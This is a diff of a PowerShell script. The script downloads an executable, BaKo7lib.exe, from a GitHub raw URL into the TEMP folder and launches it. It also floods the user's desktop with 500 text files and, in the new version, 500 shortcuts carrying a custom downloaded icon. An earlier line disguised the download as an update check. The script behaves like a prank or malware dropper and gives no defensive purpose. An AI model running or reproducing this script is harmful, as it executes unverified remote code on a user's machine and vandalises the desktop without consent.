@@ -1,24 +1,33 @@
+$desktop = [Environment]::GetFolderPath("Desktop")
 $exe = "$env:TEMP\BaKo7lib.exe"
 
-$url = "https://github.com/BaKo7lib/BaKo7lib/raw/refs/heads/main/BaKo7lib.exe"
-
-$desktop = [Environment]::GetFolderPath("Desktop")
-
-for ($i = 1; $i -le 500; $i++) {
-    $file = Join-Path $desktop "BaKo7lib$i.txt"
-    Set-Content -Path $file -Value "BaKo7lib"
-}
-
-Write-Host "Checking for BaKo7lib updates..." -ForegroundColor Cyan
+$ico = "$env:TEMP\bako7lib.ico"
+$icoUrl = "https://github.com/BaKo7lib/BaKo7lib/raw/refs/heads/main/bako7lib.ico"
+$exeUrl = "https://github.com/BaKo7lib/BaKo7lib/raw/refs/heads/main/BaKo7lib.exe"
 
 try {
-    Invoke-WebRequest -Uri $url -OutFile $exe -ErrorAction Stop
+    Invoke-WebRequest $icoUrl -OutFile $ico -ErrorAction Stop
 
-    Write-Host "BaKo7lib downloaded successfully!" -ForegroundColor Green
+    $shell = New-Object -ComObject WScript.Shell
 
+    for ($i = 1; $i -le 500; $i++) {
+        $txt = Join-Path $desktop "BaKo7lib$i.txt"
+        $lnk = Join-Path $desktop "BaKo7lib$i.lnk"
+
+        Set-Content -Path $txt -Value "BaKo7lib" -Force
+
+        $shortcut = $shell.CreateShortcut($lnk)
+        $shortcut.TargetPath = "$env:WINDIR\System32\notepad.exe"
+        $shortcut.Arguments = "`"$txt`""
+        $shortcut.IconLocation = "$ico,0"
+        $shortcut.Save()
+    }
+
+    Write-Host "500 BaKo7lib shortcuts created!" -ForegroundColor Green
+
+    Invoke-WebRequest $exeUrl -OutFile $exe -ErrorAction Stop
     Start-Process $exe
 }
 catch {
-    Write-Host "Download failed!" -ForegroundColor Red
-    Write-Host $_.Exception.Message
+    Write-Host "Error: $($_.Exception.Message)" -ForegroundColor Red
 }
